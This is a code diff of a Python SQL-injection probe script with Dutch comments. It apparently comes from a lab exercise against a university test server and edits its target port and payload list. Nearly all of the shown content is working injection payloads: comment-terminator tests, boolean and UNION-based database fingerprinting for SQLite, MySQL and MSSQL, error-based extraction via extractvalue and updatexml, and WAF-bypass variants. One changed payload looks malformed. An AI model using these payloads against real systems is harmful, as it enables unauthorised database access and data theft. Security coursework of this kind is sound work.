@@ -14,7 +14,7 @@ Categorieën:
 import urllib.parse, urllib.request, urllib.error
 import json, sys
 
-BASE = "http://cns-test.idlab.uantwerpen.be:50010/search?q="
+BASE = "http://cns-test.idlab.uantwerpen.be:50013/search?q="
 
 # De payloads staan in de vorm: test' <injectie>
 # - `-- ` (met spatie!) is comment in SQLite/MSSQL
@@ -34,14 +34,14 @@ PROBES = [
     ("dash_no_sp",         "test'--"),          # vaak GEEN comment
     ("hash",               "test'#"),           # MySQL
     ("block_open",         "test'/*"),          # onafgesloten = rest comment
-    ("block_pair",         "test'/**/"),        # inline
+    ("block_pair",         "test'SELECT/ndata/nFROM/nParts"),        # inline
 
     # --- boolean-based (vergelijk shape met baseline) ---
     ("bool_true_dash",     "test' AND '1'='1'-- "),
     ("bool_false_dash",    "test' AND '1'='2'-- "),
     ("bool_true_num",      "test' AND 1=1-- "),
     ("bool_false_num",     "test' AND 1=2-- "),
-    ("bool_waf_bypass",    "test'/**/AND/**/1=1-- "),
+    ("bool_waf_bypass",    "test'/**/AND/**/1=1--"),
     ("bool_open_comment",  "test' AND 1=1/*"),
 
     # --- OR-truc (meer resultaten dan baseline) ---
@@ -58,9 +58,9 @@ PROBES = [
 
     # --- fingerprinting ---
     # SQLite (past bij "unrecognized token" / "near X: syntax error")
-    ("sqlite_version",     "test' UNION SELECT sqlite_version(),NULL-- "),
-    ("sqlite_master",      "test' UNION SELECT name,sql FROM sqlite_master-- "),
-    ("sqlite_tables",      "test' UNION SELECT name,NULL FROM sqlite_master WHERE type='table'-- "),
+    ("sqlite_version",     "test' UNION SELECT sqlite_version(),NULL--"),
+    ("sqlite_master",      "test' UNION SELECT name,sql FROM sqlite_master--"),
+    ("sqlite_tables",      "test' UNION SELECT name,NULL FROM sqlite_master WHERE type='table'--"),
     # MySQL
     ("mysql_version",      "test' UNION SELECT version(),NULL-- "),
     ("mysql_db",           "test' UNION SELECT database(),NULL-- "),
@@ -75,18 +75,18 @@ PROBES = [
     ("mssql_sysuser",      "test' UNION SELECT system_user,NULL-- "),
 
     # --- error-based (werkt als error-body terugkomt) ---
-    ("err_cast",           "test' AND 1=CAST('a' AS INT)-- "),
-    ("err_extractvalue",   "test' AND extractvalue(1,concat(0x7e,version()))-- "),
-    ("err_updatexml",      "test' AND updatexml(1,concat(0x7e,version()),1)-- "),
+    ("err_cast",           "test' AND 1=CAST('a' AS INT)--"),
+    ("err_extractvalue",   "test' AND extractvalue(1,concat(0x7e,version()))--"),
+    ("err_updatexml",      "test' AND updatexml(1,concat(0x7e,version()),1)--"),
 
     # --- WAF bypass-varianten ---
-    ("waf_upper",          "test' Or 1=1-- "),
-    ("waf_mixed",          "test' oR 1=1-- "),
-    ("waf_comment_split",  "test' OR/**/1=1-- "),
-    ("waf_newline",        "test'\nOR 1=1-- "),
-    ("waf_tab",            "test'\tOR\t1=1-- "),
-    ("waf_urlenc_or",      "test' %4f%52 1=1-- "),
-    ("waf_concat_pipe",    "test'||(SELECT 'a')||'"),
+    ("waf_upper",          "test' Or 1=1--"),
+    ("waf_mixed",          "test' oR 1=1--"),
+    ("waf_comment_split",  "test' OR/**/1=1--"),
+    ("waf_newline",        "test'\nOR 1=1--"),
+    ("waf_tab",            "test'\tOR\t1=1--"),
+    ("waf_urlenc_or",      "test' %4f%52 1=1--"),
+    ("waf_concat_pipe",    "test'||(SELECT'a')||'"),
 ]
 
 
